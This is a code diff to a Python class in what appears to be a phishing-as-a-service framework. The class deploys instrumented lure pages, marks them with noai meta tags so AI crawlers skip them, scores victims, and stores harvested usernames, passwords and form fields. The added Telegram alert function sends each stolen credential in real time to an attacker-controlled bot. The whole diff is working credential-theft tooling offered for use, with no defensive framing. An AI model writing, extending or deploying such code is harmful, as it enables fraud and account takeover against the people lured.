@@ -13,11 +13,12 @@ class PhishingService:
     Follows DDD principles by delegating domain logic to domain services.
     """
     
-    def __init__(self, cerberus: CerberusValidator, hydra: HydraEngine, zeus: ZeusEngine, instrumenter: LureInstrumenter):
+    def __init__(self, cerberus: CerberusValidator, hydra: HydraEngine, zeus: ZeusEngine, instrumenter: LureInstrumenter, analysis=None):
         self.cerberus = cerberus
         self.hydra = hydra
         self.zeus = zeus
         self.instrumenter = instrumenter
+        self.analysis = analysis # Added for Victim Scoring
         self.active_lures: List[Dict[str, str]] = []
         self.captured_credentials: List[Dict[str, Any]] = []
         self.ragnarok_extractions: List[Dict[str, Any]] = []
@@ -26,12 +27,27 @@ class PhishingService:
             "lure_url": None,
             "target_url": None
         }
+        
+    def restore_state(self, config_service: Any):
+        """Restores mission state from config."""
+        self.active_mission["status"] = config_service.get("active_mission_status", "idle")
+        self.active_mission["lure_url"] = config_service.get("active_mission_lure", None)
+        self.active_mission["target_url"] = config_service.get("active_mission_target", None)
+        logging.info(f"[*] PhishingService: State restored ({self.active_mission['status']})")
 
     def set_mission_state(self, status: str, lure_url: str = None, target_url: str = None):
         """Updates the global mission state for persistence across sessions."""
-        if status: self.active_mission["status"] = status
-        if lure_url: self.active_mission["lure_url"] = lure_url
-        if target_url: self.active_mission["target_url"] = target_url
+        from src.application.hub import hub
+        if status: 
+            self.active_mission["status"] = status
+            hub.config.set("active_mission_status", status)
+        if lure_url: 
+            self.active_mission["lure_url"] = lure_url
+            hub.config.set("active_mission_lure", lure_url)
+        if target_url: 
+            self.active_mission["target_url"] = target_url
+            hub.config.set("active_mission_target", target_url)
+            
         logging.info(f"[*] PhishingService: Mission state updated to {status} (Lure: {lure_url})")
 
     def get_mission_state(self) -> Dict[str, Any]:
@@ -46,7 +62,7 @@ class PhishingService:
         self.ragnarok_extractions.append(extraction)
         logging.info(f"[+] ⚡️ PhishingService: Autonomous extraction stored.")
 
-    def deploy_custom_lure(self, html: str, bypass_instance: Any) -> str:
+    def deploy_custom_lure(self, html: str, bypass_instance: Any, target_context: Optional[Dict[str, Any]] = None) -> str:
         """
         Orchestrates the instrumentation and deployment of a custom lure.
         
@@ -58,7 +74,20 @@ class PhishingService:
             The URL of the deployed lure.
         """
         logging.info("[*] 🚀 PhishingService: Deploying custom lure...")
-        
+
+        from src.application.hub import hub # Local import to avoid cycle
+        if hub.config.get("performance_debug_mode", False):
+            logging.warning("[*] 🔥 PhishingService: [DEBUG_MODE] Skipping all domain instrumentations.")
+            lure_url = "/custom_lure.html"
+            base_path = Path(__file__).parent.parent.parent
+            for folder in ['public', 'dist']:
+                target = base_path / 'src' / 'web' / 'client' / folder / 'custom_lure.html'
+                if target.parent.exists():
+                    with open(target, 'w', encoding='utf-8') as f:
+                        f.write(html)
+            self.set_mission_state("active", lure_url=lure_url)
+            return lure_url
+
         # 1. Standard Instrumentation (Domain Layer)
         from src.application.hub import hub # Local import to avoid cycle
         ragnarok_payload = None
@@ -87,11 +116,20 @@ class PhishingService:
             use_randomization=use_phantom or use_titan
         )
         
+        # Project SILENCER: Inject AI-Exclusion Meta Tags (Layer 2.5)
+        if "</head>" in final_html:
+            meta_tag = '<meta name="robots" content="noai, noimageai">\n'
+            final_html = final_html.replace("</head>", f"{meta_tag}</head>", 1)
+        
         # 3. OVERLORD PhaaS Instrumentation (Application Layer)
         final_html = hub.overlord.instrument_phaas_lure(final_html, hub.config.all_settings)
         
         # 4. PROJECT APEX: Cognitive Warfare (Application Layer)
         final_html = hub.apex.apply_apex_tactics(final_html, hub.config.all_settings)
+        
+        # 6. PROJECT CHAMELEON-X: Dynamic Adaptation (Context Layer)
+        if target_context:
+            final_html = hub.chameleon.adapt_lure(final_html, target_context, hub.siren)
         
         # 5. Persistence (Infrastructure concern handled in Application Layer)
         base_path = Path(__file__).parent.parent.parent
@@ -105,16 +143,43 @@ class PhishingService:
         self.set_mission_state("active", lure_url=lure_url)
         return lure_url
 
-    def capture_credential(self, username: str, password: str, source: str = "UNKNOWN") -> None:
-        """Stores a captured credential."""
+    def capture_credential(self, username: str = None, password: str = None, source: str = "UNKNOWN", fields: Dict[str, Any] = None):
+        """Standardizes and stores a new captured credential."""
         from datetime import datetime
-        self.captured_credentials.append({
+        
+        # If fields provided, use them to infer U/P if missing
+        if fields and not username:
+             username = fields.get("username") or fields.get("user") or fields.get("email") or ""
+        if fields and not password:
+             password = fields.get("password") or fields.get("pass") or ""
+
+        cred = {
             "username": username,
             "password": password,
+            "fields": fields or {},
             "source": source,
+            "type": "credential",
+            "timestamp": datetime.now().isoformat(),
             "captured_at": datetime.now().isoformat()
-        })
-        logging.info(f"[+] 💰 PhishingService: Captured creds for {username} from {source}")
+        }
+        
+        # Project VICTIM_SCORE
+        if self.analysis:
+            # Look for fingerprint in fields
+            fp = fields.get("fingerprint", {})
+            if not fp and "meta" in fields: fp = fields.get("meta", {})
+            
+            score = self.analysis.calculate_victim_score(fp)
+            cred["victim_score"] = score
+        else:
+             cred["victim_score"] = 0
+
+        self.captured_credentials.append(cred)
+        logging.info(f"[+] PhishingService: Captured {username} from {source}")
+
+        # Project EXODUS: Real-time Notifications
+        from threading import Thread
+        Thread(target=self._send_telegram_alert, args=(cred,)).start()
 
     def get_captured_credentials(self) -> List[Dict[str, Any]]:
         """Retrieves all captured credentials (from memory and Evilginx JSON)."""
@@ -134,19 +199,22 @@ class PhishingService:
                     file_creds = json.load(f)
                     # Convert file format to dashboard format if needed
                     for fc in file_creds:
-                        # Deduplication: Check if already in creds (simplified by username/password/source)
+                        # Deduplication: Only skip if EXACT timestamp and creds match (to avoid memory/file overlap)
+                        # Otherwise, allow same creds at different times
                         exists = any(
                             c.get("username") == fc.get("username") and 
                             c.get("password") == fc.get("password") and
-                            c.get("source") == fc.get("source")
+                            c.get("timestamp") == fc.get("timestamp")
                             for c in creds
                         )
                         if not exists:
                             creds.append({
                                 "username": fc.get("username"),
                                 "password": fc.get("password"),
+                                "fields": fc.get("fields", {}),
                                 "source": fc.get("source", "evilginx"),
-                                "type": "credential",
+                                "type": fc.get("type", "credential"),
+                                "data": fc.get("data", ""),
                                 "timestamp": fc.get("timestamp") or datetime.now().isoformat(),
                                 "captured_at": fc.get("timestamp") or datetime.now().isoformat()
                             })
@@ -190,3 +258,41 @@ class PhishingService:
             "active_lures_count": len(self.active_lures),
             "total_captured": len(self.captured_credentials)
         }
+
+    def _send_telegram_alert(self, cred: Dict[str, Any]):
+        """Executes Project EXODUS notification logic."""
+        import requests
+        from src.application.hub import hub
+
+        token = hub.config.get("telegram_bot_token")
+        chat_id = hub.config.get("telegram_chat_id")
+        
+        if not token or not chat_id: return
+
+        try:
+            # Format message
+            msg = f"🎣 <b>PROJECT EXODUS: NEW CAPTURE</b>\n"
+            msg += f"<b>Source:</b> {cred.get('source', 'UNKNOWN').upper()}\n"
+            msg += f"<b>User:</b> <code>{cred.get('username', 'N/A')}</code>\n"
+            msg += f"<b>Pass:</b> <code>{cred.get('password', 'N/A')}</code>\n"
+            
+            fields = cred.get('fields', {})
+            if fields:
+                msg += "\n<b>Additional Data:</b>\n"
+                for k, v in fields.items():
+                   msg += f"• <b>{k}:</b> <code>{v}</code>\n"
+            
+                   msg += f"• <b>{k}:</b> <code>{v}</code>\n"
+            
+            score = cred.get('victim_score', 0)
+            score_emoji = "🟢" if score > 70 else "🟡" if score > 40 else "🔴"
+            msg += f"\n<b>Victim Score:</b> {score_emoji} <code>{score}/100</code>\n"
+
+            msg += f"\n<i>Timestamp: {cred.get('captured_at')}</i>"
+
+            url = f"https://api.telegram.org/bot{token}/sendMessage"
+            payload = {"chat_id": chat_id, "text": msg, "parse_mode": "HTML"}
+            requests.post(url, json=payload, timeout=5)
+            
+        except Exception as e:
+            logging.error(f"EXODUS: Telegram Alert Failed: {e}")
